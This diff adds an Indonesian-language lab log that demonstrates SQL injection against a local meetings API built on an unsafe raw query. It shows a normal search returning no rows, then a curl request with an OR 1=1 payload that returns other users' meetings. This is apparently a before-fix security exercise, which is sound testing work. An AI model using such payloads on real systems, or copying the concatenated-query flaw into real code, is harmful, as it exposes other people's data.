@@ -1,0 +1,16 @@
+# A05 SQL SEBELUM (kode LAB: $queryRawUnsafe dengan q disambung ke teks SQL), sebagai Budi (tidak punya meeting) — 2026-12-19T17:14:54+07:00
+$ curl -s -G -b .lab/budi.txt --data-urlencode "q=LAB" http://localhost:3000/api/v1/meetings/   # pencarian normal
+HTTP/1.1 200 OK
+content-type: application/json
+jumlah baris: 0
+
+$ curl -s -G -b .lab/budi.txt --data-urlencode "q=%' OR 1=1 -- " http://localhost:3000/api/v1/meetings/
+HTTP/1.1 200 OK
+content-type: application/json
+jumlah baris: 7
+{"id":1,"sessionCode":"LAB-M06-LECTURE","title":"Synthetic database lecture"}
+{"id":159,"sessionCode":"LAB-M06-REVIEW","title":"Synthetic prototype review"}
+{"id":277,"sessionCode":"LAB-233M","title":"Meetnggg"}
+{"id":278,"sessionCode":"LAB-233A","title":"asdasdasdsadas"}
+{"id":280,"sessionCode":"PAW-VAL-A01","title":"abcderf"}
+... (2 baris lain dipotong)
